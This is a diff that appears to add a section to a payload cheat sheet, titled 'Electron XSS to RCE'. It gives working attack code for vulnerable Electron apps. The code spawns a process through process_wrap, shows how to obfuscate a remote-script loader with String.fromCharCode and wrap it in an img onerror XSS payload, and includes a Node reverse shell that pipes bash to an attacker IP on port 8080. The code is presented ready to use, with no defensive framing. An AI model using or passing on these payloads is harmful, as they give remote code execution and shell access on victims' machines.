@@ -181,3 +181,42 @@ header('location: https://victim.com/benign.json')
 ```json
 {"xss":"<script>alert(1)</script>"}
 ```
+
+## Electron XSS to RCE
+
+### Popping Gnome calculator on Ubuntu
+
+Serve the following from the attacker's page.
+
+```js
+var Process = process.binding('process_wrap').Process;
+var proc = new Process();
+proc.onexit = function(a,b) {};
+var env = process.env;
+var env_ = [];
+for (var key in env) env_.push(key+'='+env[key]);
+proc.spawn({file:'/usr/bin/gnome-calculator',cwd:null,windowsVerbatimArguments:false,detached:false,envPairs:env_,stdio:[{type:'ignore'},{type:'ignore'},{type:'ignore'}]});
+```
+
+Encode the following payload pointing to the script above in `eval(String.fromCharCode(x,x,x))` format. You can use https://www.martineve.com/2007/05/15/javascript-eval-string-fromcharcode-encoder/ to do this.
+
+```js
+var js = document.createElement('script'); js.type = 'text/javascript'; js.src = 'http://example.com/script.js'; document.body.appendChild(js);
+```
+
+Your final XSS payload should look like this.
+
+```html
+<img src=x onerror=eval(String.fromCharCode(...))>
+```
+
+### Creating a reverse shell on Ubuntu
+
+Make sure to replace `your_ip_goes_here` with your host and follow the same steps as above to import the malicious script into the vulnerable Electron application.
+
+```js
+var net = require("net"), sh = require("child_process").exec("/bin/bash");
+var client = new net.Socket();
+client.connect(8080, "your_ip_goes_here", function(){client.pipe(sh.stdin);sh.stdout.pipe(client);
+sh.stderr.pipe(client);});
+```
